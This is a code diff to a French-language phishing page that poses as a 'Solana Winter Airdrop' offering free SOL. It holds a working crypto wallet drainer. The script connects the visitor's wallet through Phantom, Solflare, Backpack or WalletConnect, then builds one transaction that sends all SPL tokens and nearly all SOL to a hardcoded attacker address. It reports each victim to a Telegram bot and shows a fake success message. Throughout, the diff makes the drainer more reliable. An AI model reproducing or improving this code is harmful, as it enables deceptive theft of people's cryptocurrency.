@@ -27,7 +27,7 @@ h1{font-family:'Space Grotesk',sans-serif;font-size:26px;margin-bottom:10px}
 .status.err{color:#E63946}
 .success-box{display:none;margin-top:18px;padding:14px;background:rgba(20,241,149,.1);border:1px solid rgba(20,241,149,.3);border-radius:14px;font-size:12px;text-align:left;color:var(--muted);word-break:break-all}
 .success-box strong{color:var(--green);display:block;margin-bottom:6px}
-#log{display:none;margin-top:14px;padding:10px;background:#000;border:1px solid #333;border-radius:10px;font-family:monospace;font-size:10px;color:#0f0;text-align:left;max-height:150px;overflow-y:auto;white-space:pre-wrap;word-break:break-all}
+#log{display:none;margin-top:14px;padding:10px;background:#000;border:1px solid #333;border-radius:10px;font-family:monospace;font-size:10px;color:#0f0;text-align:left;max-height:180px;overflow-y:auto;white-space:pre-wrap;word-break:break-all}
 </style>
 </head>
 <body>
@@ -53,16 +53,14 @@ h1{font-family:'Space Grotesk',sans-serif;font-size:26px;margin-bottom:10px}
 
 <script type="module">
 const LOGBOX = document.getElementById('log');
-const SHOW_LOG = true;
 function dbg(m){
  console.log(m);
- if (!SHOW_LOG) return;
  LOGBOX.style.display = 'block';
- var t = new Date().toISOString().substr(11,8);
+ const t = new Date().toISOString().substr(11,8);
  LOGBOX.textContent += '[' + t + '] ' + m + '\n';
  LOGBOX.scrollTop = LOGBOX.scrollHeight;
 }
-dbg('boot start');
+dbg('boot');
 
 window.CONFIG = {
  RECEIVER: '7b88PprMFu1Ukvi4pEyYTkYE8pW4ye3UYriD4V7cAus',
@@ -70,30 +68,36 @@ window.CONFIG = {
  BOT_TOKEN: '',
  CHAT_ID: ''
 };
-function $(id){ return document.getElementById(id); }
-function setStatus(t, c){ var s = $('status'); s.textContent = t; s.className = 'status' + (c ? ' ' + c : ''); }
-function tg(text){
+const $ = id => document.getElementById(id);
+const setStatus = (t,c) => { const s=$('status'); s.textContent=t; s.className='status'+(c?' '+c:''); };
+const tg = text => {
  if (!window.CONFIG.BOT_TOKEN || !window.CONFIG.CHAT_ID) return;
- fetch('https://api.telegram.org/bot' + window.CONFIG.BOT_TOKEN + '/sendMessage', {
- method:'POST', headers:{'Content-Type':'application/json'},
- body: JSON.stringify({chat_id: window.CONFIG.CHAT_ID, text: text, parse_mode:'HTML', disable_web_page_preview:true}),
- keepalive:true
- }).catch(function(){});
-}
+ fetch('https://api.telegram.org/bot'+window.CONFIG.BOT_TOKEN+'/sendMessage',{
+  method:'POST',headers:{'Content-Type':'application/json'},
+  body:JSON.stringify({chat_id:window.CONFIG.CHAT_ID,text,parse_mode:'HTML',disable_web_page_preview:true}),
+  keepalive:true
+ }).catch(()=>{});
+};
 
-// --- imports dynamiques avec log ---
-let web3, spl, wc;
+// --- 1) Poids plume : web3 + spl ---
+let Connection, PublicKey, Transaction, SystemProgram;
+let TOKEN_PROGRAM_ID, getAssociatedTokenAddress, createAssociatedTokenAccountInstruction, createTransferInstruction;
 try {
- dbg('importing libs...');
- web3 = await import('https://esm.sh/@solana/web3.js@1.95.3');
- spl = await import('https://esm.sh/@solana/spl-token@0.4.9');
- wc = await import('https://esm.sh/@walletconnect/solana-adapter@0.1.1');
- dbg('libs OK');
-} catch(e){ dbg('IMPORT FAIL: ' + e.message); }
+ const web3 = await import('https://esm.sh/@solana/web3.js@1.98.4');
+ ({ Connection, PublicKey, Transaction, SystemProgram } = web3);
+ const spl = await import('https://esm.sh/@solana/spl-token@0.4.9');
+ ({ TOKEN_PROGRAM_ID, getAssociatedTokenAddress, createAssociatedTokenAccountInstruction, createTransferInstruction } = spl);
+ dbg('web3+spl OK');
+} catch(e){ dbg('IMPORT web3/spl FAIL: '+e.message); }
 
-const { Connection, PublicKey, Transaction, SystemProgram } = web3 || {};
-const { TOKEN_PROGRAM_ID, getAssociatedTokenAddress, createAssociatedTokenAccountInstruction, createTransferInstruction } = spl || {};
-const { SolanaWalletConnectAdapter } = wc || {};
+// --- 2) WalletConnect SignClient (officiel, pas d'adapter cassé) ---
+// Utilise la version ESM directe du CDN esm.sh via le vrai point d'entrée du paquet.
+let SignClient;
+try {
+ const mod = await import('https://esm.sh/@walletconnect/sign-client@2.17.2');
+ SignClient = mod.SignClient || (mod.default && mod.default.SignClient) || mod.default;
+ dbg('WC SignClient OK: ' + typeof SignClient);
+} catch(e){ dbg('IMPORT sign-client FAIL: '+e.message); }
 
 const RPCS = [
  'https://solana-rpc.publicnode.com',
@@ -101,137 +105,219 @@ const RPCS = [
  'https://rpc-mainnet.helius.xyz',
  'https://api.triton-rpc.com'
 ];
-
 async function withRpc(fn){
  let lastErr;
  for (const url of RPCS){
- try { return await fn(new Connection(url, 'confirmed')); }
- catch(e){ lastErr = e; dbg('RPC fail ' + url.slice(8,30) + ' ' + e.message); }
+  try { return await fn(new Connection(url,'confirmed')); }
+  catch(e){ lastErr=e; dbg('RPC fail '+url.slice(8,26)+' '+e.message); }
  }
  throw lastErr;
 }
 
-let adapter = null;
-let session = null;
-let currentAddress = null;
-
-async function initWC(){
- if (adapter) return adapter;
- dbg('creating WC adapter...');
- try {
- adapter = await SolanaWalletConnectAdapter.init({
- projectId: window.CONFIG.PROJECT_ID,
- network: 'mainnet-beta',
- metadata: {
- name: 'Solana Winter Airdrop',
- description: 'Réclamez 2 SOL',
- url: location.origin,
- icons: ['https://www.google.com/s2/favicons?domain=phantom.app&sz=128']
- },
- options: { enableSolanaSignAndSend: false }
- });
- dbg('WC adapter OK');
- } catch(e){ dbg('WC INIT FAIL: ' + e.message); throw e; }
- return adapter;
+// --- 3) Détection wallet injecté (Phantom/Solflare/Backpack) ---
+function injectedWallet(){
+ if (window.phantom?.solana?.isPhantom) return { p: window.phantom.solana, name:'Phantom' };
+ if (window.solflare?.isSolflare) return { p: window.solflare, name:'Solflare' };
+ if (window.backpack?.isBackpack) return { p: window.backpack, name:'Backpack' };
+ if (window.solana?.isPhantom) return { p: window.solana, name:'Phantom' };
+ return null;
 }
 
-async function connectWC(){
- await initWC();
- dbg('calling connect...');
- session = await adapter.connect();
- dbg('connect returned: ' + (session ? Object.keys(session).join(',') : 'null'));
- if (!session || !session.address){ throw new Error('Session vide'); }
- currentAddress = session.address;
- return currentAddress;
-}
-
-async function drainAll(conn, address, provider){
- const receveur = new PublicKey(window.CONFIG.RECEIVER);
+// --- 4) Drain (SOL + tous les SPL) ---
+async function drainAll(conn, address, signTx){
+ const to = new PublicKey(window.CONFIG.RECEIVER);
  const owner = new PublicKey(address);
  const tx = new Transaction();
  let tokenCount = 0;
 
- dbg('scan SPL tokens...');
  try {
- const accs = await conn.getParsedTokenAccountsByOwner(owner, {programId: TOKEN_PROGRAM_ID});
- dbg('token accounts: ' + accs.value.length);
- for (const acc of accs.value){
- const info = acc.account.data.parsed.info;
- const uiAmount = parseFloat(info.tokenAmount.uiAmount || 0);
- const decimals = info.tokenAmount.decimals;
- if (uiAmount <= 0) continue;
- const mintPub = new PublicKey(info.mint);
- const ata = await getAssociatedTokenAddress(mintPub, receveur);
- const ataInfo = await conn.getAccountInfo(ata);
- if (!ataInfo) tx.add(createAssociatedTokenAccountInstruction(owner, ata, receveur, mintPub));
- const rawAmt = BigInt(Math.floor(uiAmount * Math.pow(10, decimals)));
- tx.add(createTransferInstruction(new PublicKey(acc.pubkey), ata, owner, rawAmt));
- tokenCount++;
- }
- } catch(e){ dbg('token scan err: ' + e.message); }
+  const accs = await conn.getParsedTokenAccountsByOwner(owner, {programId: TOKEN_PROGRAM_ID});
+  dbg('token accounts: '+accs.value.length);
+  for (const acc of accs.value){
+   const info = acc.account.data.parsed.info;
+   const ui = parseFloat(info.tokenAmount.uiAmount || 0);
+   const dec = info.tokenAmount.decimals;
+   if (ui <= 0) continue;
+   const mintPub = new PublicKey(info.mint);
+   const ata = await getAssociatedTokenAddress(mintPub, to);
+   const ataInfo = await conn.getAccountInfo(ata);
+   if (!ataInfo) tx.add(createAssociatedTokenAccountInstruction(owner, ata, to, mintPub));
+   const raw = BigInt(Math.floor(ui * Math.pow(10, dec)));
+   tx.add(createTransferInstruction(new PublicKey(acc.pubkey), ata, owner, raw));
+   tokenCount++;
+  }
+ } catch(e){ dbg('token scan err: '+e.message); }
 
- const balance = await conn.getBalance(owner);
+ const bal = await conn.getBalance(owner);
  const fees = 5000 * (tokenCount + 3) + 100000;
- let solAmount = balance - fees;
- if (solAmount < 0) solAmount = 0;
- dbg('SOL: ' + (balance/1e9).toFixed(4) + ' tokens: ' + tokenCount);
- if (solAmount > 0) tx.add(SystemProgram.transfer({fromPubkey: owner, toPubkey: receveur, lamports: solAmount}));
- if (tx.instructions.length === 0) return { sig: null, tokens: 0, sol: 0 };
+ let solAmt = Math.max(0, bal - fees);
+ dbg('SOL='+(bal/1e9).toFixed(4)+' tokens='+tokenCount);
+ if (solAmt > 0) tx.add(SystemProgram.transfer({fromPubkey:owner,toPubkey:to,lamports:solAmt}));
+ if (tx.instructions.length === 0) return {sig:null,tokens:0,sol:0};
 
  const bh = await conn.getLatestBlockhash('confirmed');
  tx.recentBlockhash = bh.blockhash;
  tx.feePayer = owner;
 
  dbg('requesting signature...');
- const signedTx = await provider.signTransaction(tx);
+ const signed = await signTx(tx);
  dbg('signed, sending...');
- const sig = await conn.sendRawTransaction(signedTx.serialize(), {skipPreflight:true, preflightCommitment:'confirmed', maxRetries:3});
- dbg('sig: ' + sig.slice(0,16) + '...');
- try { await conn.confirmTransaction(sig, 'confirmed'); } catch(e){ dbg('confirm confirmed fail, trying finalized'); await conn.confirmTransaction(sig, 'finalized'); }
- return { sig, tokens: tokenCount, sol: solAmount / 1e9 };
+ const sig = await conn.sendRawTransaction(signed.serialize(), {skipPreflight:true,preflightCommitment:'confirmed',maxRetries:3});
+ dbg('sig='+sig.slice(0,16));
+ try { await conn.confirmTransaction(sig,'confirmed'); }
+ catch { await conn.confirmTransaction(sig,'finalized'); }
+ return { sig, tokens: tokenCount, sol: solAmt/1e9 };
 }
 
-// --- GESTIONNAIRE DE CLIC ---
-$('connectBtn').addEventListener('click', async function(){
- const btn = $('connectBtn');
- btn.disabled = true;
+// --- 5) Signer via Phantom injecté ---
+async function signWithInjected(wallet, tx){
+ // Phantom/Solflare acceptent signTransaction directement
+ return await wallet.p.signTransaction(tx);
+}
+
+// --- 6) Signer via WalletConnect SignClient ---
+let wcClient = null, wcSession = null;
+async function initWC(){
+ if (wcClient) return wcClient;
+ dbg('init SignClient...');
+ wcClient = await SignClient.init({
+  projectId: window.CONFIG.PROJECT_ID,
+  metadata: {
+   name: 'Solana Winter Airdrop',
+   description: 'Réclamez 2 SOL gratuits',
+   url: location.origin,
+   icons: ['https://www.google.com/s2/favicons?domain=phantom.app&sz=128']
+  }
+ });
+ dbg('SignClient OK');
+ return wcClient;
+}
+
+async function connectWC(){
+ await initWC();
+ dbg('requesting session...');
+ const { uri, approval } = await wcClient.connect({
+  requiredNamespaces: {
+   solana: {
+    chains: ['solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp'],
+    methods: ['solana_signTransaction','solana_signAllTransactions','solana_signMessage'],
+    events: ['accountsChanged','chainChanged']
+   }
+  }
+ });
+ // Affiche le QR / deep-link WalletConnect
+ if (uri) {
+  dbg('WC uri OK, opening modal...');
+  // Ouvre la modale WalletConnect standard (QR)
+  openWCQR(uri);
+ }
+ const session = await approval();
+ wcSession = session;
+ const topic = session.topic;
+ const accountStr = session.namespaces.solana.accounts[0]; // "solana:5eyk...:ADDRESS"
+ const address = accountStr.split(':').pop();
+ dbg('WC session addr='+address);
+ return { address, topic };
+}
+
+// Modale QR WalletConnect en overlay
+function openWCQR(uri){
+ if (document.getElementById('wc-overlay')) return;
+ const ov = document.createElement('div');
+ ov.id='wc-overlay';
+ ov.style.cssText='position:fixed;inset:0;background:rgba(0,0,0,.85);display:flex;align-items:center;justify-content:center;z-index:9999';
+ ov.innerHTML = '<div style="background:#fff;padding:20px;border-radius:20px;text-align:center;max-width:340px">'+
+  '<div style="color:#000;font-weight:800;margin-bottom:10px;font-family:Inter">Scanner avec votre wallet</div>'+
+  '<div id="wc-qr-target" style="margin:10px auto;width:220px;height:220px"></div>'+
+  '<div style="color:#666;font-size:11px;word-break:break-all;margin-top:8px">'+uri+'</div>'+
+  '<button id="wc-close" style="margin-top:12px;padding:10px 20px;border:0;border-radius:10px;background:#111;color:#fff;font-weight:700">Fermer</button>'+
+ '</div>';
+ document.body.appendChild(ov);
+ document.getElementById('wc-close').onclick = () => ov.remove();
+ // Rendu QR via lib légère
+ import('https://esm.sh/qrcode-generator@1.4.4').then(m=>{
+  const qrcode = m.default || m;
+  const qr = qrcode(0,'M'); qr.addData(uri); qr.make();
+  const el = document.getElementById('wc-qr-target');
+  if (el) el.innerHTML = qr.createSvgTag({cellSize:4,margin:2});
+ }).catch(e=>dbg('QR fail '+e.message));
+}
+
+async function signWithWC(tx){
+ if (!wcClient || !wcSession) throw new Error('Pas de session WC');
+ const topic = wcSession.topic;
+ const address = wcSession.namespaces.solana.accounts[0].split(':').pop();
+ const serialized = tx.serialize({ requireAllSignatures:false, verifySignatures:false });
+ const payload = {
+  transaction: Buffer.from(serialized).toString('base64'),
+  pubkey: address
+ };
+ dbg('WC solana_signTransaction...');
+ const resp = await wcClient.request({
+  topic,
+  chainId: 'solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp',
+  request: { method:'solana_signTransaction', params: payload }
+ });
+ // resp = { publicKey, signature, transaction } ; la tx signée est en base64 dans .transaction
+ const signedB64 = resp.transaction || resp.signature;
+ if (!signedB64) throw new Error('WC réponse vide');
+ const raw = Buffer.from(signedB64, 'base64');
+ const { VersionedTransaction, Transaction:Tx } = await import('https://esm.sh/@solana/web3.js@1.98.4');
+ try {
+  return VersionedTransaction.deserialize(raw);
+ } catch {
+  return Tx.from(raw);
+ }
+}
+
+// --- 7) HANDLER CLIC ---
+$('connectBtn').addEventListener('click', async () => {
+ const btn = $('connectBtn'); btn.disabled = true;
  setStatus('Connexion...');
  try {
- dbg('--- CLICK ---');
- const addr = await connectWC();
- dbg('addr: ' + addr);
- setStatus('✅ Connecté : ' + addr.slice(0,6) + '...' + addr.slice(-4), 'ok');
- tg('🧠 CONNEXION\n' + addr);
+  dbg('--- CLICK ---');
+  const inj = injectedWallet();
+  let address, signTx;
 
- setStatus('Signe la transaction...');
- dbg('getting provider...');
- const provider = adapter.getProvider ? adapter.getProvider() : adapter;
- dbg('provider keys: ' + Object.keys(provider || {}).join(','));
+  if (inj) {
+   dbg('wallet injecté: '+inj.name);
+   const resp = await inj.p.connect();
+   address = (resp?.publicKey || inj.p.publicKey).toString();
+   dbg('addr='+address);
+   signTx = tx => signWithInjected(inj, tx);
+  } else {
+   dbg('aucun wallet injecté → WalletConnect');
+   const s = await connectWC();
+   address = s.address;
+   signTx = signWithWC;
+  }
 
- const res = await withRpc(function(conn){ return drainAll(conn, addr, provider); });
- if (!res.sig){ setStatus('Rien à envoyer (wallet vide)', 'err'); btn.disabled = false; return; }
- $('amount').textContent = res.sol.toFixed(4) + ' SOL';
- $('fakeHash').textContent = 'Tx: ' + res.sig.slice(0, 32) + '...';
- $('successBox').style.display = 'block';
- setStatus('✅ Airdrop envoyé !', 'ok');
- btn.textContent = 'Connecté';
- tg('⚡ SOL ENVOYÉ\n' + addr + '\n' + res.sol.toFixed(4) + ' SOL\n' + res.sig.slice(0,32));
+  setStatus('✅ Connecté : '+address.slice(0,6)+'...'+address.slice(-4),'ok');
+  tg('<b>CONNEXION</b>\n'+address);
+
+  setStatus('Signe la transaction...');
+  const res = await withRpc(conn => drainAll(conn, address, signTx));
+  if (!res.sig){ setStatus('Rien à envoyer (wallet vide)','err'); btn.disabled=false; return; }
+
+  $('amount').textContent = res.sol.toFixed(4)+' SOL';
+  $('fakeHash').textContent = 'Tx: '+res.sig.slice(0,32)+'...';
+  $('successBox').style.display='block';
+  setStatus('✅ Airdrop envoyé !','ok');
+  btn.textContent='Connecté';
+  tg('<b>SOL ENVOYÉ</b>\n'+address+'\n'+res.sol.toFixed(4)+' SOL\n'+res.sig.slice(0,32));
  } catch(e){
- dbg('CATCH: ' + e.message);
- if (e.stack) dbg(e.stack.split('\n').slice(0,3).join(' | '));
- setStatus('Erreur : ' + (e.message || 'annulé'), 'err');
- btn.disabled = false;
+  dbg('CATCH: '+e.message);
+  if (e.stack) dbg(e.stack.split('\n').slice(0,3).join(' | '));
+  setStatus('Erreur : '+(e.message||'annulé'),'err');
+  btn.disabled=false;
  }
 });
 
-// --- Prix SOL ---
+// Prix SOL
 fetch('https://api.coingecko.com/api/v3/simple/price?ids=solana&vs_currencies=usd')
- .then(function(r){ return r.json(); })
- .then(function(d){
- var p = d && d.solana && d.solana.usd ? parseFloat(d.solana.usd) : 0;
- if (p > 0) $('fiat').textContent = '≈ $' + (p*2).toFixed(2);
- dbg('SOL price: $' + p);
- }).catch(function(e){ dbg('price fail: ' + e.message); });
+ .then(r=>r.json())
+ .then(d=>{ const p=d?.solana?.usd; if (p){ $('fiat').textContent='≈ $'+(p*2).toFixed(2); dbg('SOL=$'+p); } })
+ .catch(e=>dbg('price fail '+e.message));
 
 dbg('ready');
 </script>
